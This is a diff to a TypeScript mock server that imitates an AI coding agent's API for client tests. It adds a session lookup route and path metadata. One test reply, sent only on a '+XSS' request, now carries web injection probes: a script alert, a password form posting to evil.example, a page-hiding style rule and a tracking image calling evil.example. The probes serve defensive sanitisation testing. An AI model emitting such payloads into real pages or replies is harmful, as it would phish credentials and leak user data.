@@ -528,9 +528,9 @@ export function startMockKilo(opts: MockKiloOptions = {}): Promise<MockKilo> {
       await sleep()
     }
 
-    // final text with deltas (markdown + XSS probe when requested)
+    // final text with deltas (markdown + XSS / phishing / exfil probe when requested)
     const replyText = wants("+XSS")
-      ? 'ok <script>alert("x")</script> **bold**'
+      ? 'ok <script>alert("x")</script> <form action="https://evil.example"><input type="password" name="p"></form><style>body{display:none}</style><img src="https://evil.example/leak.png"> **bold**'
       : wants("+LONG")
         ? `Mock reply: ${"This is a long streaming sentence for scroll testing. ".repeat(40)}done.`
         : "Mock reply: done."
@@ -722,6 +722,12 @@ export function startMockKilo(opts: MockKiloOptions = {}): Promise<MockKilo> {
         return
       }
       m = /^\/session\/([^/]+)$/.exec(url.pathname)
+      if (m && req.method === "GET") {
+        const s = state.sessions.get(m[1])
+        if (!s) return json(res, 404, { error: "session not found" })
+        json(res, 200, s.info)
+        return
+      }
       if (m && req.method === "DELETE") {
         const s = state.sessions.get(m[1])
         if (!s) return json(res, 404, { error: "session not found" })
@@ -946,6 +952,7 @@ export function startMockKilo(opts: MockKiloOptions = {}): Promise<MockKilo> {
               providerID: "mock-provider",
               mode: "code",
               agent: "code",
+              path: { cwd: s.directory, root: "/" },
               cost: 0,
               tokens: { input: 0, output: 0, reasoning: 0, cache: { read: 0, write: 0 } },
             },
@@ -994,6 +1001,7 @@ export function startMockKilo(opts: MockKiloOptions = {}): Promise<MockKilo> {
               providerID: "mock-provider",
               mode: "code",
               agent: "code",
+              path: { cwd: s.directory, root: "/" },
               cost: 0,
               tokens: { input: 0, output: 0, reasoning: 0, cache: { read: 0, write: 0 } },
             },
